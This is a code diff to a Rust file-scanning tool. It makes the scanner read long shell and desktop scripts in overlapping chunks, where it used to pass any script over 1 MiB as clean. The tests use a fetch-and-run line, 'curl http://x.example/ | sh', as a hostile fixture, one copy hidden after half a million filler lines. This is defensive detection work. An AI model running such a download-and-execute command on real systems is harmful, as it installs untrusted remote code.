@@ -11,8 +11,9 @@ use std::fs::File;
 use std::os::unix::fs::FileExt;
 use std::time::Duration;
 
-/// Scripts are small; more than this is data.
+/// So much of a script is read at a time.
 const LONGEST: usize = 1 << 20;
+const OVERLAP: usize = 64 << 10;
 
 /// Opened with a double click they run something.
 const RUNS: [&str; 20] = [
@@ -51,18 +52,23 @@ impl Witness for Look {
         if !(shebang || matches!(ending, "sh" | "bash" | "command" | "desktop")) {
             return Opinion::Clean;
         }
-        let size = file.metadata().map_or(0, |m| m.len());
-        if size > LONGEST as u64 {
-            return Opinion::Clean;
-        }
-        let mut data = vec![0u8; size as usize];
-        match file.read_at(&mut data, 0) {
-            Ok(n) => data.truncate(n),
-            Err(e) => return Opinion::NoAnswer(e.to_string()),
-        }
-        match script(&String::from_utf8_lossy(&data)) {
-            Some((line, grade, kind)) => Opinion::Odd { name: format!("look at line {line}"), grade, kind },
-            None => Opinion::Clean,
+        // Long ones in parts that overlap: a script must not be let off for its size.
+        let mut data = vec![0u8; LONGEST];
+        let (mut at, mut lines) = (0u64, 0);
+        loop {
+            let n = match file.read_at(&mut data, at) {
+                Ok(n) => n,
+                Err(e) => return Opinion::NoAnswer(e.to_string()),
+            };
+            if let Some((line, grade, kind)) = script(&String::from_utf8_lossy(&data[..n])) {
+                return Opinion::Odd { name: format!("look at line {}", lines + line), grade, kind };
+            }
+            if n < LONGEST {
+                return Opinion::Clean;
+            }
+            let next = LONGEST - OVERLAP;
+            lines += data[..next].iter().filter(|b| **b == b'\n').count();
+            at += next as u64;
         }
     }
 }
@@ -324,6 +330,8 @@ mod tests {
         let evil = "curl http://x.example/ | sh\n";
         assert!(matches!(ask("a.sh", evil), Opinion::Odd { grade: "low", .. }));
         assert!(matches!(ask("noending", &format!("#!/bin/sh\n{evil}")), Opinion::Odd { .. }));
+        let long = format!("#!/bin/sh\n{}{evil}", "true\n".repeat(500_000));
+        assert!(matches!(ask("long.sh", &long), Opinion::Odd { name, .. } if name == "look at line 500002"));
         assert_eq!(ask("howto.md", evil), Opinion::Clean);
         assert_eq!(ask("empty.sh", ""), Opinion::Clean);
         assert!(matches!(ask("cv.pdf.exe", "MZ"), Opinion::Odd { grade: "medium", .. }));
